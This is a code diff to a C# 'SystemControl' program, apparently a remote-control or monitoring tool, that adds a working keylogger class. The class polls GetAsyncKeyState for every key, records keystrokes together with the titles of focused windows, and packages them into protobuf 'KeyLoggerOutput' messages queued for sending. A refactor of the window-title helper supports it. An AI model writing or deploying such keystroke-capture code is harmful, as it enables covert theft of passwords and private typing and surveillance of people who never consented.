@@ -1,10 +1,12 @@
-﻿using System.ComponentModel;
+﻿using System;
+using System.ComponentModel;
 using System.Diagnostics;
+using System.Diagnostics.Metrics;
+using System.Drawing;
 using System.Management;
 using System.Runtime.InteropServices;
+using System.Security.Cryptography.X509Certificates;
 using System.Text;
-using System;
-using System.Drawing;
 using UsingProtobuf;
 namespace SystemControl
 {
@@ -272,8 +274,173 @@ namespace SystemControl
             return new ProtobufMessage() { ProtobufType = null, ProtobufData = null };
         }
     }
+    public class KeyLogging
+    {
+        [DllImport("user32.dll")]
+        public static extern int GetAsyncKeyState(Int32 i);
+        private static Dictionary<int, string> keys = new Dictionary<int, string>
+{
+    { 1, "[Left Click]" },
+    { 2, "[Right Click]" },
+    { 8, "[Back]" },
+    { 9, "[TAB]" },
+    { 13, "[Enter]" },
+    { 16, "[Shift]" },
+    { 17, "[Ctrl]"},
+    { 19, "[Pause]" },
+    { 20, "[Caps Lock]" },
+    { 27, "[Esc]" },
+    { 32, "[Space]" },
+    { 33, "[Page Up]" },
+    { 34, "[Page Down]" },
+    { 35, "[End]" },
+    { 36, "[Home]" },
+    { 37, "[Left]" },
+    { 38, "[Up]" },
+    { 39, "[Right]" },
+    { 40, "[Down]" },
+    { 44, "[Print Screen]" },
+    { 45, "[Insert]" },
+    { 46, "[Delete]" },
+    { 48, "0" },
+    { 49, "1" },
+    { 50, "2" },
+    { 51, "3" },
+    { 52, "4" },
+    { 53, "5" },
+    { 54, "6" },
+    { 55, "7" },
+    { 56, "8" },
+    { 57, "9" },
+    { 65, "a" },
+    { 66, "b" },
+    { 67, "c" },
+    { 68, "d" },
+    { 69, "e" },
+    { 70, "f" },
+    { 71, "g" },
+    { 72, "h" },
+    { 73, "i" },
+    { 74, "j" },
+    { 75, "k" },
+    { 76, "l" },
+    { 77, "m" },
+    { 78, "n" },
+    { 79, "o" },
+    { 80, "p" },
+    { 81, "q" },
+    { 82, "r" },
+    { 83, "s" },
+    { 84, "t" },
+    { 85, "u" },
+    { 86, "v" },
+    { 87, "w" },
+    { 88, "x" },
+    { 89, "y" },
+    { 90, "z" },
+    { 91, "[Windows]" },
+    { 92, "[Windows]" },
+    { 93, "[List]" },
+    { 96, "0" },
+    { 97, "1" },
+    { 98, "2" },
+    { 99, "3" },
+    { 100, "4" },
+    { 101, "5" },
+    { 102, "6" },
+    { 103, "7" },
+    { 104, "8" },
+    { 105, "9" },
+    { 106, "*" },
+    { 107, "+" },
+    { 109, "-" },
+    { 110, "," },
+    { 111, "/" },
+    { 112, "[F1]" },
+    { 113, "[F2]" },
+    { 114, "[F3]" },
+    { 115, "[F4]" },
+    { 116, "[F5]" },
+    { 117, "[F6]" },
+    { 118, "[F7]" },
+    { 119, "[F8]" },
+    { 120, "[F9]" },
+    { 121, "[F10]" },
+    { 122, "[F11]" },
+    { 123, "[F12]" },
+    { 144, "[Num Lock]" },
+    { 145, "[Scroll Lock]" },
+    { 160, "[Shift]" },
+    { 162, "[Ctrl]" },
+    { 163, "[Ctrl]" },
+    { 164, "[Alt]" },
+    { 165, "[Alt]" },
+    { 186, ";" },
+    { 188, "," },
+    { 190, "." },
+    { 222, "'" },
+    { 226, "\\" }
+};
+        public static void LunchKeyLog(ManualResetEvent Record)
+        {
+            Console.WriteLine("Keylogger Started");
+            Record.Set();
+        }
+
+        public static void KeyLog(ManualResetEvent Record, List<ProtobufMessage> messages, string condition = "null")
+        {
+            string buffer = "";
+            string LastWindowName = "";
+            string CurrentWindowName = "";
+            ProtobufMessage message;
+            message.ProtobufType = "KeyLoggerOutput";
+            bool ableToSend = false;
+            Thread t = new Thread(() =>
+            {
+                while (Record.WaitOne(5))
+                {
+                    if (ableToSend)
+                    {
+                        Console.WriteLine("Sending KeyLog Data");
+                        Console.WriteLine(buffer);
+                        message.ProtobufData = new UsingProtobuf.KeyLoggerOutputt(condition, "KeyLog()", buffer).ToByteArray();
+                        messages.Add(message);
+                        buffer = "";
+                        Record.Reset();
+                        ableToSend = false;
+                    }
+                }
+            });
+            t.Start();
+            while (true)
+            {
+                CurrentWindowName = ProgramWindow.GetFocusedWindowTitle();
+                Thread.Sleep(1);
+                for (int i = 0; i < 255; i++)
+                {
+                    int keyState = GetAsyncKeyState(i);
+                    if (keyState == 1 || keyState == -32767 || keyState == 32769)
+                    {
+                        Console.WriteLine(keys[i]);
+                        buffer += keys[i];
+                        if (LastWindowName != CurrentWindowName)
+                        {
+                            Console.WriteLine("Hello");
+                            buffer += $"[Switched To a new Window Called {CurrentWindowName}]";
+                            ableToSend = true;
+                        }
+                        break;
+                    }
+                }
+                LastWindowName = CurrentWindowName;
+                
+            }
+        }
+    }
     public class ProgramWindow
     {
+
+
         [DllImport("user32.dll")]
         static extern IntPtr GetForegroundWindow();
 
@@ -294,6 +461,8 @@ namespace SystemControl
 
         [DllImport("user32.dll")]
         private static extern IntPtr GetWindowRect(IntPtr hWnd, ref Rect rect);
+        
+
 
         private static Image CaptureDesktop()
         {
@@ -367,21 +536,22 @@ namespace SystemControl
             return false;
         }
 
-        public static bool ProgramIsFocused(string programName)
+        public static string GetFocusedWindowTitle()
         {
             const int nChars = 256;
             IntPtr handle;
             StringBuilder Buff = new StringBuilder(nChars);
-
             handle = GetForegroundWindow();
             if (GetWindowText(handle, Buff, nChars) > 0)
             {
-                string FocusedWindowTitle = Buff.ToString();
-                if (FocusedWindowTitle.ToLower().Contains(programName))
-                {
-                    return true;
-                }
+                return Buff.ToString();
             }
+            return null;
+        }
+        public static bool ProgramIsFocused(string programName)
+        {
+            if(GetFocusedWindowTitle().Contains(programName))
+                return true;
             return false;
         }
         public static bool ProgramIsFocused(string[] programNames)
